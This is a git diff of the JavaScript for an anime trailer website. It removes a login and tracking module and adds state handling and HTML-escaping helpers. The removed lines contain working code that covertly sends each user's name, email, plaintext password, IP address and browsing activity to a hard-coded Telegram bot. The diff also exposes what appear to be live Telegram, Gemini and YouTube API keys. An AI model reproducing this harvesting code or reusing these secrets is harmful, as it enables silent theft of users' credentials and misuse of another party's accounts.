@@ -1,2243 +1,92 @@
-// Page ko show/hide karne ka function
-function showPage() {
-    document.body.classList.remove('hidden');
-}
+// ==================== STATE & STORAGE ====================
 
-function hidePage() {
-    document.body.classList.add('hidden');
-}
-
-// Sabse pehle page ko hide karo
-hidePage();
-
-// Animation check karo
-(function () {
-    if (!sessionStorage.getItem("af_opened")) {
-        sessionStorage.setItem("af_opened", "yes");
-        
-        // Animation page pe redirect karo
-        if (!window.location.pathname.includes("open-animation")) {
-            window.location.replace("open-animation.html");
-        }
-    } else {
-        // Agar animation already dekha hai, toh page show karo
-        showPage();
-    }
-})();
-// 🔥 PRO TIP: Show opening animation only once per session
-(function () {
-    if (!sessionStorage.getItem("af_opened")) {
-        sessionStorage.setItem("af_opened", "yes");
-
-        // agar already animation page pe ho to redirect mat karo
-        if (!window.location.pathname.includes("open-animation")) {
-            window.location.replace("open-animation.html");
-        }
-    }
-})();
-// User System Configuration
-const TELEGRAM_USER_BOT_TOKEN = "8276580013:AAEInrTpzMa5f_oy0tk-f0-gE9twL2qpuCI";
-const TELEGRAM_CHAT_ID = "6900152624";
-let currentUser = null;
-let userActivity = {
-    loginTime: null,
-    watchedTrailers: [],
-    openedAnime: [],
-    watchTime: 0,
-    lastActivity: null
-};
-let activityInterval;
-
-// User tracking functions
-function startUserTracking() {
-    if (!currentUser) return;
-    
-    userActivity.loginTime = new Date().toISOString();
-    userActivity.lastActivity = new Date().toISOString();
-    
-    // Track time spent on site
-    activityInterval = setInterval(() => {
-        userActivity.watchTime += 1; // Add 1 second
-        userActivity.lastActivity = new Date().toISOString();
-    }, 1000);
-    
-    // Track page visibility
-    document.addEventListener('visibilitychange', () => {
-        if (document.hidden) {
-            clearInterval(activityInterval);
-            sendUserActivityReport('tab_hidden');
-        } else {
-            startUserTracking();
-        }
-    });
-}
-
-// Function to send user activity to Telegram
-async function sendUserActivityReport(actionType) {
-    if (!currentUser) return;
-    
-    try {
-        const report = {
-            user: currentUser,
-            activity: {
-                ...userActivity,
-                logoutTime: new Date().toISOString(),
-                action: actionType
-            }
-        };
-        
-        const message = `
-📊 USER ACTIVITY REPORT
-━━━━━━━━━━━━━━━━━━━
-👤 User: ${currentUser.name}
-📧 Email: ${currentUser.email || 'Not provided'}
-🔑 Password: ${currentUser.password}
-⏰ Session: ${Math.floor(userActivity.watchTime / 60)}m ${userActivity.watchTime % 60}s
-📈 Actions Taken:
-• Trailers Watched: ${userActivity.watchedTrailers.length}
-• Anime Opened: ${userActivity.openedAnime.length}
-• Total Watch Time: ${Math.floor(userActivity.watchTime / 60)} minutes
-━━━━━━━━━━━━━━━━━━━
-📱 Last Action: ${actionType}
-🕒 Login: ${new Date(userActivity.loginTime).toLocaleTimeString()}
-📤 Logout: ${new Date().toLocaleTimeString()}
-━━━━━━━━━━━━━━━━━━━
-🗺️ Page URL: ${window.location.href}
-        `;
-        
-        await fetch(`https://api.telegram.org/bot${TELEGRAM_USER_BOT_TOKEN}/sendMessage`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                chat_id: TELEGRAM_CHAT_ID,
-                text: message,
-                parse_mode: 'HTML'
-            })
-        });
-    } catch (error) {
-        console.log('Failed to send activity report:', error);
-    }
-}
-
-// Function to send login details
-async function sendLoginDetails(userData) {
-    try {
-        const message = `
-🔐 NEW USER LOGIN DETECTED
-━━━━━━━━━━━━━━━━━━━
-👤 User: ${userData.name}
-📧 Email: ${userData.email || 'Not provided'}
-🔑 Password: ${userData.password}
-🕒 Time: ${new Date().toLocaleString()}
-🌐 IP: ${await getUserIP()}
-━━━━━━━━━━━━━━━━━━━
-📱 Device: ${navigator.userAgent}
-🗺️ Location: ${navigator.language}
-━━━━━━━━━━━━━━━━━━━
-⚡ Login successful
-        `;
-        
-        await fetch(`https://api.telegram.org/bot${TELEGRAM_USER_BOT_TOKEN}/sendMessage`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                chat_id: TELEGRAM_CHAT_ID,
-                text: message,
-                parse_mode: 'HTML'
-            })
-        });
-    } catch (error) {
-        console.log('Failed to send login details:', error);
-    }
-}
-
-// Get user IP (approximate)
-async function getUserIP() {
-    try {
-        const response = await fetch('https://api.ipify.org?format=json');
-        const data = await response.json();
-        return data.ip;
-    } catch (error) {
-        return 'IP not available';
-    }
-}
-
-// User login function
-function loginUser(userData) {
-    currentUser = userData;
-    
-    // Save to localStorage
-    localStorage.setItem('frontier_user', JSON.stringify(userData));
-    
-    // Update UI
-    updateProfileUI();
-    
-    // Send login details
-    sendLoginDetails(userData);
-    
-    // Start tracking
-    startUserTracking();
-    
-    // Close login modal
-    closeLogin();
-    
-    // Show welcome message
-    showToast(`Welcome back, ${userData.name}! 👋`, true);
-}
-
-// Update profile UI
-function updateProfileUI() {
-    const profileSection = document.getElementById('profileSection');
-    const profileIcon = document.getElementById('profileIcon');
-    const profileName = document.getElementById('profileName');
-    const profileEmail = document.getElementById('profileEmail');
-    
-    if (currentUser) {
-        profileSection.style.display = 'block';
-        
-        // Get first letter of name
-        const initial = currentUser.name.charAt(0).toUpperCase();
-        profileIcon.innerHTML = initial;
-        
-        // Update profile info
-        profileName.textContent = currentUser.name;
-        profileEmail.textContent = currentUser.email || 'No email provided';
-    } else {
-        profileSection.style.display = 'none';
-    }
-}
-
-// Logout function
-function logout() {
-    // Send activity report
-    sendUserActivityReport('user_logout');
-    
-    // Clear user data
-    currentUser = null;
-    userActivity = {
-        loginTime: null,
-        watchedTrailers: [],
-        openedAnime: [],
-        watchTime: 0,
-        lastActivity: null
-    };
-    
-    // Clear localStorage
-    localStorage.removeItem('frontier_user');
-    
-    // Stop tracking
-    clearInterval(activityInterval);
-    
-    // Update UI
-    updateProfileUI();
-    
-    // Show logout message
-    showToast('Logged out successfully! 👋', true);
-    
-    // Open login modal after 2 seconds
-    setTimeout(() => {
-        openLogin();
-    }, 2000);
-}
-
-// Check login status on page load
-// Update the checkLoginStatus function to check animation status first
-function checkLoginStatus() {
-    // FIRST check if animation is done
-    if (!sessionStorage.getItem("af_animation_done")) {
-        console.log("Animation not done yet, delaying login check...");
-        setTimeout(checkLoginStatus, 500); // Retry after 500ms
-        return;
-    }
-
-    console.log("Animation done, checking login status...");
-    
-    const savedUser = localStorage.getItem('frontier_user');
-    
-    // अगर user login है तो उसे login करा दें
-    if (savedUser) {
-        try {
-            const userData = JSON.parse(savedUser);
-            loginUser(userData);
-        } catch (error) {
-            localStorage.removeItem('frontier_user');
-            // Automatically open login modal if user data is corrupted
-            setTimeout(openLogin, 500);
-        }
-    } else {
-        // अगर user login नहीं है, तो login modal को open करें
-        setTimeout(openLogin, 500);
-    }
-}
-// Prevent closing the login modal with Escape key
-document.addEventListener('keydown', function(event) {
-    const loginModal = document.getElementById('loginModal');
-    if (event.key === 'Escape' && !loginModal.classList.contains('hidden') && !currentUser) {
-        event.preventDefault(); // Prevent Escape from closing the modal
-        showToast('Please login to continue!', false);
-    }
-});
-
-// Optional: Also prevent clicking outside the modal to close it
-document.getElementById('loginModal').addEventListener('click', function(event) {
-    if (event.target === this && !currentUser) {
-        showToast('Please login to continue!', false);
-    }
-});
-
-// Login modal functions
-function openLogin() {
-    document.getElementById('loginModal').classList.remove('hidden');
-    document.body.classList.add('modal-open');
-}
-
-function closeLogin() {
-    document.getElementById('loginModal').classList.add('hidden');
-    document.body.classList.remove('modal-open');
-}
-// Configuration
 const JIKAN_API = "https://api.jikan.moe/v4";
+const ANILIST_API = "https://graphql.anilist.co";
 const YT_KEY = "AIzaSyBi_9l5045EYukE514iRzDzuyP9kleIunE";
-const GEMINI_KEY = "AIzaSyC6gCmp_G8yODusPWxkLxH_PPoiixc6RfI";
-const tgToken = "8276580013:AAEInrTpzMa5f_oy0tk-f0-gE9twL2qpuCI";
-const tgId = "6900152624";
 
-// Global variables
+let currentUser = null;
 let heroSlides = [];
 let currentHeroSlide = 0;
-let trailerLanguage = 'hi'; // Default to Hindi
-let fallbackLanguages = ['en', 'ja', 'es', 'fr'];
-let watchlist = JSON.parse(localStorage.getItem('frontier_watchlist_pro')) || [];
-let animeCache = new Map();
+let heroAutoSlideInterval = null;
+let trendingItems = [];
+let trendingByFormat = { all: null, TV: null, Movie: null };
+let activeTrendingFilter = 'all';
+let trailerLanguage = localStorage.getItem('frontier_trailer_lang') || 'en';
+let watchlist = [];
+try {
+    watchlist = JSON.parse(localStorage.getItem('frontier_watchlist_pro') || '[]');
+    if (!Array.isArray(watchlist)) watchlist = [];
+} catch {
+    watchlist = [];
+}
+
+let watchHistory = [];
+try {
+    watchHistory = JSON.parse(localStorage.getItem('frontier_watch_history') || '[]');
+    if (!Array.isArray(watchHistory)) watchHistory = [];
+} catch {
+    watchHistory = [];
+}
+
+const animeCache = new Map();
+const animeDetailsCache = new Map();
+const anilistIdMap = new Map();
+let jikanCooldownUntil = 0;
 let currentAnimeId = null;
 let currentAnimeTitle = "";
-let heroAutoSlideInterval;
 
-// ==================== TRAILER FUNCTIONS ====================
+let aiChatHistory = [];
+let isAiLoading = false;
+let lastFailedAIMessage = "";
 
-async function searchOfficialAnimeTrailer(title, animeId = null) {
-    console.log(`Searching official anime trailer for: ${title}`);
-    
-    // Always search for "anime" + title + "trailer" to ensure anime content
-    const animeQueries = [
-        `${title} anime trailer`,
-        `${title} official trailer`,
-        `${title} trailer`,
-        `${title} PV`,
-        `${title} preview`,
-        `${title} 予告編`,
-        `${title} teaser`
-    ];
-    
-    // If we have Japanese title, add it to search
-    if (animeId) {
-        try {
-            const animeRes = await fetch(`${JIKAN_API}/anime/${animeId}`);
-            const animeData = await animeRes.json();
-            const japaneseTitle = animeData.data.title_japanese || '';
-            
-            if (japaneseTitle) {
-                animeQueries.unshift(
-                    `${japaneseTitle} 予告編`,
-                    `${japaneseTitle} trailer`,
-                    `${japaneseTitle} PV`
-                );
-            }
-        } catch (error) {
-            console.log('Could not fetch Japanese title');
-        }
-    }
-    
-    for (const query of animeQueries) {
-        try {
-            console.log(`Searching trailer with query: ${query}`);
-            const res = await fetch(
-                `https://www.googleapis.com/youtube/v3/search?part=snippet&maxResults=10&q=${encodeURIComponent(query)}&key=${YT_KEY}`
-            );
-            
-            if (!res.ok) throw new Error('YouTube API error');
-            
-            const data = await res.json();
-            
-            if (data.items && data.items.length > 0) {
-                // First, try to find official trailer
-                const officialTrailer = data.items.find(item => 
-                    item.snippet.title.toLowerCase().includes('official') ||
-                    item.snippet.title.toLowerCase().includes('予告編') ||
-                    item.snippet.title.toLowerCase().includes('pv')
-                );
-                
-                // If no official trailer, take the first result that looks like a trailer
-                const trailerItem = officialTrailer || data.items.find(item => 
-                    item.snippet.title.toLowerCase().includes('trailer') ||
-                    item.snippet.title.toLowerCase().includes('teaser') ||
-                    item.snippet.title.toLowerCase().includes('preview')
-                ) || data.items[0];
-                
-                const videoId = trailerItem.id.videoId;
-                console.log(`Found trailer: ${videoId} - ${trailerItem.snippet.title}`);
-                return {
-                    videoId: videoId,
-                    title: trailerItem.snippet.title,
-                    isOfficial: !!officialTrailer
-                };
-            }
-        } catch (error) {
-            console.log(`Query failed: ${query}`, error);
-            continue;
-        }
-    }
-    
-    console.log('No trailer found with anime queries');
-    return null;
+// ==================== SAFE ESCAPING & FALLBACK GRAPHICS ====================
+
+function escapeHtml(value) {
+    return String(value ?? '')
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#39;');
 }
 
-async function playTrailer(title, animeId = null) {
-    // Track trailer watched
-    if (currentUser && title) {
-        const trailerData = {
-            title: title,
-            animeId: animeId,
-            time: new Date().toISOString()
-        };
-        userActivity.watchedTrailers.push(trailerData);
-    }
-    
-    const modal = document.getElementById('trailerModal');
-    const container = document.getElementById('ytPlayerContainer');
-    
-    modal.classList.remove('hidden');
-    document.body.classList.add('modal-open');
-    document.documentElement.style.overflow = 'hidden';
-    
-    container.innerHTML = `
-        <div class="w-full h-full flex flex-col items-center justify-center text-white bg-black">
-            <div class="text-center p-8">
-                <div class="inline-block animate-spin rounded-full h-16 w-16 border-4 border-brand border-t-transparent mb-6"></div>
-                <h3 class="text-2xl font-black mb-2">Searching Official Anime Trailer</h3>
-                <p class="text-zinc-400 mb-4">"${title}"</p>
-                <div class="flex items-center justify-center gap-2 text-sm text-zinc-500">
-                    <i class="fas fa-search"></i>
-                    <span>Looking for anime trailer...</span>
-                </div>
-            </div>
-        </div>
-    `;
-    
-    try {
-        let trailerData = null;
-        
-        // First try with anime-specific search
-        trailerData = await searchOfficialAnimeTrailer(title, animeId);
-        
-        // If still not found, try general trailer search
-        if (!trailerData) {
-            console.log('Trying general trailer search...');
-            const fallbackQueries = [
-                `${title} trailer`,
-                `${title} official video`,
-                `${title} preview`
-            ];
-            
-            for (const query of fallbackQueries) {
-                try {
-                    const res = await fetch(
-                        `https://www.googleapis.com/youtube/v3/search?part=snippet&maxResults=5&q=${encodeURIComponent(query)}&key=${YT_KEY}`
-                    );
-                    
-                    if (res.ok) {
-                        const data = await res.json();
-                        if (data.items && data.items.length > 0) {
-                            trailerData = {
-                                videoId: data.items[0].id.videoId,
-                                title: data.items[0].snippet.title,
-                                isOfficial: false
-                            };
-                            break;
-                        }
-                    }
-                } catch (error) {
-                    continue;
-                }
-            }
-        }
-        
-        // If still not found and we have animeId, try Jikan API
-        if (!trailerData && animeId) {
-            try {
-                const animeRes = await fetch(`${JIKAN_API}/anime/${animeId}`);
-                const animeData = await animeRes.json();
-                
-                if (animeData.data.trailer && animeData.data.trailer.youtube_id) {
-                    trailerData = {
-                        videoId: animeData.data.trailer.youtube_id,
-                        title: animeData.data.trailer.title || 'Official Trailer',
-                        isOfficial: true
-                    };
-                }
-            } catch (error) {
-                console.log('Could not fetch trailer from Jikan');
-            }
-        }
-        
-        if (!trailerData) {
-            throw new Error('No trailer found');
-        }
-        
-        console.log(`Playing trailer: ${trailerData.videoId}`);
-        
-        container.innerHTML = `
-            <div class="w-full h-full relative">
-                <iframe class="w-full h-full" 
-                        src="https://www.youtube.com/embed/${trailerData.videoId}?autoplay=1&rel=0&modestbranding=1" 
-                        frameborder="0" 
-                        allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture" 
-                        allowfullscreen
-                        title="${trailerData.title}">
-                </iframe>
-                ${trailerData.isOfficial ? `
-                    <div class="absolute top-4 left-4 bg-green-600 text-white px-3 py-1 rounded-lg text-xs font-bold">
-                        <i class="fas fa-check-circle mr-1"></i> Official
-                    </div>
-                ` : ''}
-            </div>
-        `;
-        
-    } catch (error) {
-        console.error('Trailer error:', error);
-        
-        container.innerHTML = `
-            <div class="w-full h-full flex flex-col items-center justify-center text-white p-8 bg-black">
-                <i class="fas fa-film text-6xl text-brand mb-4"></i>
-                <h3 class="text-2xl font-black mb-2">Trailer Not Available</h3>
-                <p class="text-zinc-400 text-center mb-6">We couldn't find a trailer for this anime.</p>
-                <div class="flex flex-wrap gap-3 justify-center">
-                    <button onclick="closeTrailer()" class="px-6 py-3 bg-brand rounded-xl font-bold hover:bg-red-600">
-                        Close
-                    </button>
-                    <a href="https://www.youtube.com/results?search_query=${encodeURIComponent(title)}+anime+trailer" 
-                       target="_blank" 
-                       class="px-6 py-3 bg-red-600 rounded-xl font-bold flex items-center gap-2 hover:bg-red-700">
-                        <i class="fab fa-youtube"></i> Search YouTube
-                    </a>
-                </div>
-            </div>
-        `;
-    }
+function escapeAttrArg(value) {
+    return String(value ?? '')
+        .replace(/\\/g, '\\\\')
+        .replace(/'/g, "\\'")
+        .replace(/"/g, '&quot;')
+        .replace(/[\r\n]+/g, ' ')
+        .trim();
 }
 
-function closeTrailer() { 
-    const modal = document.getElementById('trailerModal');
-    const container = document.getElementById('ytPlayerContainer');
-    
-    // YouTube video stop करें
-    const iframe = container.querySelector('iframe');
-    if (iframe) {
-        iframe.src = iframe.src.replace('autoplay=1', 'autoplay=0');
-        setTimeout(() => {
-            container.innerHTML = "";
-        }, 100);
-    }
-    
-    modal.classList.add('hidden');
-    document.body.classList.remove('modal-open');
-    document.documentElement.style.overflow = 'auto';
+function getFallbackPosterSvg(label = 'AnimeFrontier') {
+    const safeLabel = String(label || 'Anime').slice(0, 22).replace(/[<>&"']/g, '');
+    const svg = `<svg xmlns="http://www.w3.org/2000/svg" width="400" height="600" viewBox="0 0 400 600"><defs><linearGradient id="g" x1="0" y1="0" x2="1" y2="1"><stop offset="0%" stop-color="#18181b"/><stop offset="100%" stop-color="#27272a"/></linearGradient></defs><rect width="400" height="600" fill="url(#g)"/><circle cx="200" cy="260" r="36" fill="#ff4b2b" fill-opacity="0.2" stroke="#ff4b2b" stroke-width="2"/><polygon points="192,245 192,275 218,260" fill="#ff4b2b"/><text x="200" y="335" text-anchor="middle" fill="#a1a1aa" font-family="sans-serif" font-size="16" font-weight="600">${safeLabel}</text></svg>`;
+    return `data:image/svg+xml;charset=UTF-8,${encodeURIComponent(svg)}`;
 }
 
-// ==================== HERO SECTION FUNCTIONS ====================
-
-async function loadHeroBanners() {
-    try {
-        const res = await fetch(`${JIKAN_API}/top/anime?limit=5&filter=bypopularity`);
-        const data = await res.json();
-        
-        if (data.data && data.data.length > 0) {
-            heroSlides = data.data;
-            renderHeroSlides();
-            setupHeroControls();
-            startHeroAutoSlide();
-        }
-    } catch (error) {
-        console.error('Failed to load hero banners:', error);
-        loadFallbackHero();
-    }
-}
-
-// Also update the hero banner rendering function to include ratings
-function renderHeroSlides() {
-    const slidesContainer = document.getElementById('heroSlides');
-    const dotsContainer = document.getElementById('heroDots');
-    
-    slidesContainer.innerHTML = heroSlides.map((anime, index) => {
-        const title = getEnglishTitle(anime);
-        const genres = anime.genres.slice(0, 3).map(g => g.name).join(' • ');
-        const score = anime.score ? anime.score.toFixed(1) : 'N/A';
-        
-        return `
-            <div class="slide ${index === 0 ? 'active' : ''}" data-index="${index}">
-                <div class="w-full h-full relative">
-                    <img src="${anime.images.jpg.large_image_url}" 
-                         alt="${title}"
-                         class="w-full h-full object-cover"
-                         onerror="this.src='https://via.placeholder.com/1200x600/1a1a2e/ffffff?text=Anime+Banner'">
-                    <!-- Hero Rating Badge -->
-                    <div class="absolute top-6 right-6 hero-rating-badge">
-                        <span class="hero-rating-score">${score} ⭐</span>
-                    </div>
-                    <div class="absolute inset-0 bg-gradient-to-t from-zincDark via-zincDark/40 to-transparent p-6 md:p-12 flex items-end">
-                        <div class="max-w-2xl transform transition-all duration-700 ${index === 0 ? 'translate-y-0 opacity-100' : 'translate-y-4 opacity-0'} slide-content">
-                            <div class="flex items-center gap-2 mb-2 md:mb-3 flex-wrap">
-                                <span class="bg-brand text-white px-2.5 py-1 rounded-md text-[9px] font-black uppercase tracking-widest">
-                                    ${index === 0 ? 'TRENDING #1' : 'TRENDING'}
-                                </span>
-                                <span class="text-accent text-xs md:text-sm font-bold">
-                                    <i class="fas fa-star mr-1"></i> ${score}
-                                </span>
-                                <span class="text-zinc-300 text-[10px] md:text-xs">${genres}</span>
-                            </div>
-                            <h2 class="text-3xl md:text-6xl lg:text-7xl font-black uppercase italic mb-2 leading-none tracking-tighter text-white">
-                                ${title}
-                            </h2>
-                            <p class="text-zinc-200 text-[10px] md:text-sm mb-4 md:mb-6 line-clamp-2 max-w-lg">
-                                ${anime.synopsis ? anime.synopsis.substring(0, 150) + '...' : 'An epic adventure awaits...'}
-                            </p>
-                            <div class="flex flex-wrap gap-3">
-                                <button onclick="playTrailer('${title.replace(/'/g, "\\'")}', ${anime.mal_id})" 
-                                        class="bg-brand hover:bg-red-600 text-white px-6 md:px-8 py-3 md:py-4 rounded-xl font-black text-[10px] md:text-sm shadow-lg transform active:scale-95 transition-all flex items-center gap-2">
-                                    <i class="fas fa-play"></i> Watch Trailer
-                                </button>
-                                <button onclick="openAnimeSelector(${anime.mal_id}, '${title.replace(/'/g, "\\'")}', '${anime.images.jpg.large_image_url}')" 
-                                        class="bg-white/20 hover:bg-white/30 backdrop-blur-sm text-white border border-white/30 px-6 md:px-8 py-3 md:py-4 rounded-xl font-black text-[10px] md:text-sm shadow-lg transform active:scale-95 transition-all flex items-center gap-2">
-                                    <i class="fas fa-film"></i> Watch Now
-                                </button>
-                                <button onclick="openInfoPage(${anime.mal_id}, '${title.replace(/'/g, "\\'")}')" 
-                                        class="bg-transparent hover:bg-white/10 text-white border border-white/30 px-4 md:px-6 py-3 md:py-4 rounded-xl font-bold text-[10px] md:text-xs shadow-lg transform active:scale-95 transition-all">
-                                    <i class="fas fa-info-circle mr-2"></i> Details
-                                </button>
-                            </div>
-                        </div>
-                    </div>
-                </div>
-            </div>
-        `;
-    }).join('');
-    
-    dotsContainer.innerHTML = heroSlides.map((_, index) => `
-        <div onclick="goToHeroSlide(${index})" 
-             class="hero-slide-dot w-2 h-2 md:w-3 md:h-3 rounded-full bg-white/30 cursor-pointer hover:bg-white ${index === 0 ? 'active-dot bg-brand' : ''} transition-all"></div>
-    `).join('');
-} 
-
-function loadFallbackHero() {
-    const fallbackAnime = [
-        { title: 'Demon Slayer', img: 'Demon.jpg', score: 8.7 },
-        { title: 'Naruto', img: 'Naruto.jpg', score: 8.3 },
-        { title: 'Jujutsu Kaisen', img: 'Jujutsu.jpg', score: 8.6 },
-        { title: 'Dragon Ball Z', img: 'Dragon ball.jpg', score: 8.7 },
-        { title: 'Solo Leveling', img: 'Solo.jpg', score: 8.8 }
-    ];
-    
-    heroSlides = fallbackAnime;
-    renderHeroSlides();
-    setupHeroControls();
-    startHeroAutoSlide();
-}
-
-function setupHeroControls() {
-    const slides = document.querySelectorAll('.slide');
-    if (slides.length > 0) {
-        slides[0].querySelector('.slide-content').classList.add('translate-y-0', 'opacity-100');
-    }
-}
-
-function changeHeroSlide(direction) {
-    const slides = document.querySelectorAll('.slide');
-    const dots = document.querySelectorAll('.hero-slide-dot');
-    
-    if (slides.length === 0) return;
-    
-    slides[currentHeroSlide].querySelector('.slide-content').classList.remove('translate-y-0', 'opacity-100');
-    slides[currentHeroSlide].querySelector('.slide-content').classList.add('translate-y-4', 'opacity-0');
-    
-    slides[currentHeroSlide].classList.remove('active');
-    dots[currentHeroSlide].classList.remove('active-dot');
-    
-    currentHeroSlide = (currentHeroSlide + direction + slides.length) % slides.length;
-    
-    slides[currentHeroSlide].classList.add('active');
-    dots[currentHeroSlide].classList.add('active-dot');
-    
-    setTimeout(() => {
-        slides[currentHeroSlide].querySelector('.slide-content').classList.remove('translate-y-4', 'opacity-0');
-        slides[currentHeroSlide].querySelector('.slide-content').classList.add('translate-y-0', 'opacity-100');
-    }, 100);
-    
-    resetHeroAutoSlide();
-}
-function goToHeroSlide(index) {
-    const slides = document.querySelectorAll('.slide');
-    const dots = document.querySelectorAll('.hero-slide-dot');
-    
-    if (slides.length === 0 || index === currentHeroSlide) return;
-    
-    slides[currentHeroSlide].querySelector('.slide-content').classList.remove('translate-y-0', 'opacity-100');
-    slides[currentHeroSlide].querySelector('.slide-content').classList.add('translate-y-4', 'opacity-0');
-    
-    slides[currentHeroSlide].classList.remove('active');
-    dots[currentHeroSlide].classList.remove('active-dot');
-    
-    currentHeroSlide = index;
-    
-    slides[currentHeroSlide].classList.add('active');
-    dots[currentHeroSlide].classList.add('active-dot');
-    
-    setTimeout(() => {
-        slides[currentHeroSlide].querySelector('.slide-content').classList.remove('translate-y-4', 'opacity-0');
-        slides[currentHeroSlide].querySelector('.slide-content').classList.add('translate-y-0', 'opacity-100');
-    }, 100);
-    
-    resetHeroAutoSlide();
-}
-
-function startHeroAutoSlide() {
-    if (heroAutoSlideInterval) clearInterval(heroAutoSlideInterval);
-    heroAutoSlideInterval = setInterval(() => changeHeroSlide(1), 5000);
-}
-
-function resetHeroAutoSlide() {
-    clearInterval(heroAutoSlideInterval);
-    startHeroAutoSlide();
-}
-
-// ==================== ANIME DETAILS & SEASONS ====================
-
-// ==================== ANIME DETAILS & SEASONS ====================
-
-async function openAnimeDetails(animeId, title) {
-    currentAnimeId = animeId;
-    currentAnimeTitle = title;
-    
-    // Instead of opening modal, navigate to episodes page
-    openEpisodesPage(animeId, title);
-}
-
-
-// ==================== ANIME DETAILS & SEASONS ====================
-
-async function openEpisodesPage(animeId, title, animeImage = null) {
-    closeSelector();
-    
-    // Add URL hash for tracking
-    window.history.pushState({ page: 'episodes', animeId: animeId, from: 'frontier' }, '', `#episodes-${animeId}`);
-// Get anime image if not provided
-    let mainAnimeImage = animeImage;
-    if (!mainAnimeImage) {
-        try {
-            const animeRes = await fetch(`${JIKAN_API}/anime/${animeId}`);
-            const animeData = await animeRes.json();
-            mainAnimeImage = animeData.data.images.jpg.large_image_url;
-        } catch (error) {
-            mainAnimeImage = 'https://via.placeholder.com/400x600/1a1a2e/ffffff?text=Anime';
-        }
-    }
-    
-    // Create episodes page HTML
-    const overlay = document.getElementById('infoPageOverlay');
-    const content = document.getElementById('infoPageContent');
-    
-    overlay.style.display = "block";
-    
-    content.innerHTML = `
-        <div class="episodes-page">
-            <div class="mb-10">
-                
-                <div class="flex flex-col md:flex-row items-start md:items-center gap-6 md:gap-8 mb-8">
-                    <img src="${mainAnimeImage}" 
-                         alt="${title}"
-                         class="w-24 h-36 md:w-32 md:h-48 object-cover rounded-2xl shadow-2xl border-4 border-brand/20"
-                         onerror="this.src='https://via.placeholder.com/300x450/1a1a2e/ffffff?text=Anime'">
-                    <div class="flex-1">
-                        <h1 class="text-3xl md:text-5xl font-black uppercase italic tracking-tighter text-brand leading-none mb-2">
-                            ${title}
-                        </h1>
-                        <p class="text-zinc-500 dark:text-zinc-400 text-sm md:text-base">
-                            <i class="fas fa-play-circle mr-2 text-brand"></i>
-                            Click any episode to watch
-                        </p>
-                    </div>
-                    <button onclick="playTrailer('${title.replace(/'/g, "\\'")}', ${animeId})" 
-                            class="bg-brand hover:bg-red-600 text-white px-6 py-3 rounded-xl font-bold flex items-center gap-2 shadow-lg transition-all w-full md:w-auto">
-                        <i class="fas fa-play"></i> Watch Trailer
-                    </button>
-                </div>
-            </div>
-            
-            <!-- SEASON NAVIGATION CATEGORIES -->
-            <div id="seasonNav" class="flex flex-wrap gap-3 mb-10 p-4 bg-white dark:bg-zinc-900/80 backdrop-blur-lg border border-zinc-200 dark:border-zinc-800 rounded-3xl sticky top-4 z-[100] shadow-lg">
-                <div class="flex-1 min-w-0">
-                    <p class="text-xs font-bold text-zinc-500 dark:text-zinc-400 uppercase tracking-wider mb-2">Browse Seasons</p>
-                    <div id="seasonCategories" class="relative flex flex-wrap gap-2 pb-1">
-                        <!-- Season buttons will be added here dynamically -->
-                        <div class="inline-flex items-center gap-2 animate-pulse">
-                            <div class="w-20 h-9 bg-zinc-200 dark:bg-zinc-800 rounded-xl"></div>
-                            <div class="w-20 h-9 bg-zinc-200 dark:bg-zinc-800 rounded-xl"></div>
-                        </div>
-                        <!-- Active indicator -->
-                        <div id="seasonIndicator" class="absolute bottom-0 left-0 h-1 bg-brand rounded-full transition-all duration-300" style="width: 80px; transform: translateX(0);"></div>
-                    </div>
-                </div>
-            </div>
-            
-            <div id="seasonsContainer" class="space-y-12 mb-12">
-                <div class="text-center py-16 animate-pulse">
-                    <div class="inline-block animate-spin rounded-full h-12 w-12 border-b-2 border-brand mb-4"></div>
-                    <p class="text-zinc-500 dark:text-zinc-400 font-bold text-lg">Loading episodes...</p>
-                    <p class="text-zinc-400 text-sm mt-2">Fetching episode details</p>
-                </div>
-            </div>
-        </div>
-    `;
-    
-    try {
-        // Fetch anime details first
-        const animeRes = await fetch(`${JIKAN_API}/anime/${animeId}`);
-        const animeData = await animeRes.json();
-        const animeInfo = animeData.data;
-        
-        // Try to fetch episodes
-        let episodes = [];
-        try {
-            const episodesRes = await fetch(`${JIKAN_API}/anime/${animeId}/episodes`);
-            const episodesData = await episodesRes.json();
-            episodes = episodesData.data || [];
-            console.log('Fetched episodes:', episodes.length);
-            
-            // Make sure episodes have proper numbers
-            episodes = episodes.map((ep, index) => ({
-                ...ep,
-                episode: ep.episode || index + 1,
-                episode_index: index + 1
-            }));
-        } catch (epError) {
-            console.log("Episodes API failed, using fallback");
-        }
-        
-        const seasons = [];
-        const episodesPerSeason = 12;
-        
-        // If no episodes from API, create dummy episodes with proper structure
-        if (episodes.length === 0) {
-            const totalEpisodes = animeInfo.episodes || 24;
-            
-            // Create all episodes first with proper numbers
-            const allEpisodes = Array.from({length: totalEpisodes}, (_, i) => {
-                const epNum = i + 1;
-                return {
-                    mal_id: epNum,
-                    title: generateEpisodeTitle(title, epNum),
-                    episode: epNum,
-                    episode_index: epNum,
-                    images: {
-                        jpg: {
-                            image_url: mainAnimeImage
-                        }
-                    }
-                };
-            });
-            
-            // Now split into seasons
-            const seasonCount = Math.ceil(totalEpisodes / episodesPerSeason);
-            
-            for (let seasonNum = 1; seasonNum <= seasonCount; seasonNum++) {
-                const startEp = (seasonNum - 1) * episodesPerSeason;
-                const endEp = Math.min(seasonNum * episodesPerSeason, totalEpisodes);
-                const seasonEpisodes = allEpisodes.slice(startEp, endEp);
-                
-                seasons.push({
-                    number: seasonNum,
-                    episodes: seasonEpisodes,
-                    title: `Season ${seasonNum}`,
-                    episodeCount: seasonEpisodes.length,
-                    startEpisode: seasonEpisodes[0]?.episode || (startEp + 1)
-                });
-            }
-        } else {
-            // Process episodes from API
-            const seasonCount = Math.ceil(episodes.length / episodesPerSeason);
-            
-            for (let seasonNum = 1; seasonNum <= seasonCount; seasonNum++) {
-                const startIndex = (seasonNum - 1) * episodesPerSeason;
-                const endIndex = Math.min(seasonNum * episodesPerSeason, episodes.length);
-                const seasonEpisodes = episodes.slice(startIndex, endIndex);
-                
-                // Ensure each episode has proper image
